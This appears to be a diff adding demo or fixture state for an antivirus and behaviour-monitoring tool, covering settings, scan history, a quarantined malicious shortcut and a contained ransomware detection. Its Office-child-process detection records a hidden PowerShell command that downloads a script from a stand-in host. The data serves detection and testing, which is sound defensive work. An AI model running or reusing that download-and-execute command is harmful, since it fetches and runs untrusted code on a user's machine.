@@ -1,0 +1,309 @@
+{
+  "settings": {
+    "max_file_size_mb": 64,
+    "scan_timeout_secs": 10,
+    "block_exec": false,
+    "block_exec_budget_ms": 250,
+    "allow_copyleft_rules": false,
+    "allow_noncommercial_rules": false,
+    "allow_unspecified_rules": false,
+    "auto_install_rules": true,
+    "extra_watch_folders": [],
+    "watch_wide": true,
+    "scan_removable": true,
+    "realtime_max_mb_per_sec": 32,
+    "realtime_max_files_per_sec": 200,
+    "realtime_rescan_cooldown_secs": 600,
+    "auto_response": {
+      "quarantine_malicious": true,
+      "quarantine_suspicious": false,
+      "kill_processes": true
+    },
+    "schedule": {
+      "enabled": true,
+      "every_days": 7,
+      "weekday": null,
+      "hour": 12,
+      "only_when_idle": true,
+      "skip_on_battery": true,
+      "quiet_hours": {
+        "start": 23,
+        "end": 6
+      },
+      "defer_fullscreen": true
+    },
+    "exclusions": [
+      {
+        "kind": "path",
+        "value": "C:\\Build\\out",
+        "reason": "Build output of our own tools",
+        "reason_key": {
+          "key": "av.ex.reason_demo"
+        },
+        "added_by": "DESKTOP-DEMO\\example1",
+        "added_at": "2026-11-15T11:24:22.001041400Z"
+      }
+    ],
+    "skip_trusted_signed": true,
+    "trusted_publishers": [],
+    "known_good_online": false,
+    "scan_archives": true,
+    "defender_second_opinion": true,
+    "behaviour": {
+      "enabled": true,
+      "learning_days": 3,
+      "learning_started": null,
+      "canaries": true,
+      "stop_ransomware": true,
+      "stop_on_rules": false,
+      "memory_scan": true,
+      "network_iocs": true,
+      "block_c2": false,
+      "allow_programs": [],
+      "use_sysmon": true
+    }
+  },
+  "engine": {
+    "rules": 1843,
+    "pack": "20250921",
+    "version": "5c1e0a9b",
+    "clamd": false,
+    "iocs": {
+      "cert_sha1": 11139,
+      "c2_ips": 5,
+      "file_sha256": 0,
+      "sources": [
+        "SSL Blacklist: bundled 2026-11-04",
+        "Feodo Tracker: bundled 2026-11-04"
+      ]
+    }
+  },
+  "cache": {
+    "entries": 48210,
+    "hits": 41877,
+    "misses": 6333
+  },
+  "schedule": {
+    "last_started": "2026-11-16T11:24:22.001041400Z",
+    "last_finished": "2026-11-16T11:33:22.001041400Z",
+    "next": "2026-11-23T11:24:22.001041400Z"
+  },
+  "history": [
+    {
+      "kind": "quick",
+      "trigger": "manual",
+      "started_at": "2026-11-18T10:54:22.001041400Z",
+      "finished_at": "2026-11-18T10:58:22.001041400Z",
+      "scanned": 9412,
+      "cached": 8870,
+      "trusted": 3137,
+      "skipped": 12,
+      "timed_out": 0,
+      "infected": 0,
+      "cancelled": false
+    },
+    {
+      "kind": "removable",
+      "trigger": "usb",
+      "started_at": "2026-11-18T01:24:22.001041400Z",
+      "finished_at": "2026-11-18T01:28:22.001041400Z",
+      "scanned": 1204,
+      "cached": 0,
+      "trusted": 401,
+      "skipped": 12,
+      "timed_out": 0,
+      "infected": 0,
+      "cancelled": false
+    },
+    {
+      "kind": "quick",
+      "trigger": "scheduled",
+      "started_at": "2026-11-16T11:24:22.001041400Z",
+      "finished_at": "2026-11-16T11:28:22.001041400Z",
+      "scanned": 9380,
+      "cached": 2115,
+      "trusted": 3126,
+      "skipped": 12,
+      "timed_out": 0,
+      "infected": 1,
+      "cancelled": false
+    }
+  ],
+  "quarantine": [
+    {
+      "id": "20261104-0931-7f3a",
+      "original_path": "C:\\Users\\example1\\Downloads\\Invoice_2026.pdf.lnk",
+      "sha256": "9f2b5c0d7a1e4b3c8d6f0a2e4c6b8d0f1a3c5e7b9d1f3a5c7e9b1d3f5a7c9e1b",
+      "size": 2412,
+      "rule": "KQ_LNK_Hidden_Shell",
+      "rule_source": "Al-Khandaq rules · Al-Khandaq (GPL-3.0-only)",
+      "detected_by": "av.realtime.files",
+      "quarantined_at": "2026-11-18T09:55:22.001041400Z"
+    }
+  ],
+  "quarantine_error": null,
+  "detections": [
+    {
+      "path": "C:\\Users\\example1\\Downloads\\Invoice_2026.pdf.lnk",
+      "sha256": "9f2b5c0d7a1e4b3c8d6f0a2e4c6b8d0f1a3c5e7b9d1f3a5c7e9b1d3f5a7c9e1b",
+      "detection": {
+        "engine": "yara-x",
+        "rule": "KQ_LNK_Hidden_Shell",
+        "namespace": "khandaq",
+        "severity": "high",
+        "author": "Al-Khandaq",
+        "source": "Al-Khandaq rules (bundled, crates/khandaq-av/rules)",
+        "license": "GPL-3.0-only",
+        "description": "Shortcut that starts PowerShell with hidden, encoded or download arguments",
+        "confidence": "malicious"
+      },
+      "found_by": "av.realtime.files",
+      "found_at": "2026-11-18T09:54:22.001041400Z",
+      "second_opinion": [
+        "Microsoft Defender: threat found"
+      ],
+      "second_opinion_keys": [
+        {
+          "key": "av.opinion.defender_found"
+        }
+      ],
+      "handled_by": "policy:av-response"
+    }
+  ],
+  "selftest": {
+    "at": "2026-11-18T06:24:22.001041400Z",
+    "khandaq": "detected",
+    "khandaq_on_disk": "not_available",
+    "defender": "detected",
+    "defender_how": "real-time protection blocked it",
+    "defender_how_key": {
+      "key": "av.st.how.blocked"
+    },
+    "cleaned_up": true,
+    "caught_by": "both"
+  },
+  "defender": true,
+  "behaviour": {
+    "status": {
+      "running": true,
+      "sources": [
+        "etw:kernel-process",
+        "etw:kernel-file",
+        "etw:dns-client",
+        "etw:kernel-network"
+      ],
+      "rules": 17,
+      "rule_problems": [],
+      "canaries": [
+        {
+          "path": "C:\\Users\\example1\\Documents\\~$khandaq-canary-0.docx",
+          "sha256": "0000000000000000000000000000000000000000000000000000000000000000",
+          "state": "ok"
+        },
+        {
+          "path": "C:\\Users\\example1\\Desktop\\~$khandaq-canary-0.docx",
+          "sha256": "0000000000000000000000000000000000000000000000000000000000000000",
+          "state": "ok"
+        }
+      ],
+      "learning_until": null,
+      "events_seen": 48211,
+      "started_at": "2026-11-17T09:24:22.001041400Z",
+      "checked_at": "2026-11-18T11:23:22.001041400Z",
+      "sysmon": "not_installed",
+      "cpu_percent": 0.23
+    },
+    "detections": [
+      {
+        "id": "1762300000000-6120",
+        "at": "2026-11-18T10:42:22.001041400Z",
+        "kind": "ransomware",
+        "title": "Ransomware behaviour: files encrypted",
+        "level": "critical",
+        "rule_author": "Al-Khandaq",
+        "rule_license": "GPL-3.0-only",
+        "rule_source": "heuristic",
+        "pid": 6120,
+        "image": "C:\\Users\\example1\\Downloads\\invoice_2026.exe",
+        "cmdline": "\"C:\\Users\\example1\\Downloads\\invoice_2026.exe\"",
+        "tree": [
+          {
+            "pid": 4120,
+            "image": "C:\\Windows\\explorer.exe"
+          },
+          {
+            "pid": 6120,
+            "image": "C:\\Users\\example1\\Downloads\\invoice_2026.exe"
+          }
+        ],
+        "summary": "rewrote 14 files in a minute, 9 of them now look encrypted, 12 renamed to .locked",
+        "summary_key": {
+          "key": "bh.sum.encryption_renamed",
+          "args": {
+            "encrypted": "9",
+            "ext": "locked",
+            "n": "14",
+            "renamed": "12"
+          }
+        },
+        "evidence": {
+          "files_encrypted": "9",
+          "new_extension": "locked"
+        },
+        "state": "contained",
+        "suspended": [
+          6120
+        ],
+        "quarantined": "20261105-064747-976",
+        "simulated": false,
+        "attack": [
+          "T1486"
+        ]
+      },
+      {
+        "id": "1762290000000-7712",
+        "at": "2026-11-18T06:24:22.001041400Z",
+        "kind": "rule",
+        "title": "Suspicious Microsoft Office Child Process",
+        "level": "high",
+        "rule_id": "438025f9-5856-4663-83f7-52f878a70a50",
+        "rule_author": "Florian Roth (Nextron Systems), Markus Neis, FPT.EagleEye Team, Vadim Khrykov, Cyb3rEng, Michael Haag, Christopher Peacock @securepeacock, @scythe_io",
+        "rule_license": "DRL-1.1",
+        "rule_source": "bundled",
+        "pid": 7712,
+        "image": "C:\\Windows\\System32\\cmd.exe",
+        "cmdline": "cmd.exe /c powershell -w hidden -c iwr http://example.test/a.ps1",
+        "tree": [
+          {
+            "pid": 4120,
+            "image": "C:\\Windows\\explorer.exe"
+          },
+          {
+            "pid": 7100,
+            "image": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+            "cmdline": "WINWORD.EXE /n invoice.docm"
+          },
+          {
+            "pid": 7712,
+            "image": "C:\\Windows\\System32\\cmd.exe",
+            "cmdline": "cmd.exe /c powershell -w hidden -c iwr http://example.test/a.ps1"
+          }
+        ],
+        "summary": "matched the rule \"Suspicious Microsoft Office Child Process\"",
+        "summary_key": {
+          "key": "bh.sum.rule",
+          "args": {
+            "rule": "Suspicious Microsoft Office Child Process"
+          }
+        },
+        "evidence": {},
+        "state": "alerted",
+        "suspended": [],
+        "simulated": false,
+        "attack": [
+          "T1204.002"
+        ]
+      }
+    ]
+  }
+}
